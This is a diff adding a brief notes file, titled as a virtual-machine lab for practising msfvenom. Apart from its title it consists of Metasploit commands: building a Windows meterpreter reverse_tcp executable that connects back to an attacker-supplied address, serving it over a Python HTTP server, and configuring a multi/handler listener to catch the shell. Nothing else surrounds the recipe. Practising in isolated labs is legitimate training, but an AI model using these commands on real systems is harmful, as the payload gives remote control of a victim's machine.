@@ -1,0 +1,20 @@
+Step-by-step lab to practice Msfvenom using VMS.
+
+ip a
+192.168.x.x
+msfvenom -p windows/meterpreter/reverse_tcp LHOST=YOUR_IP LPORT=4444 -f exe > payload.exe
+---------------------------------------------------------------------------------------------------
+
+#Creating Server
+python3 -m http.server 8080
+---------------------------------------------------------------------------------------------------
+
+#Setting listner
+msfconsole
+
+use exploit/multi/handler
+set payload windows/meterpreter/reverse_tcp
+set LHOST YOUR_IP
+set LPORT 4444
+run
+---------------------------------------------------------------------------------------------------
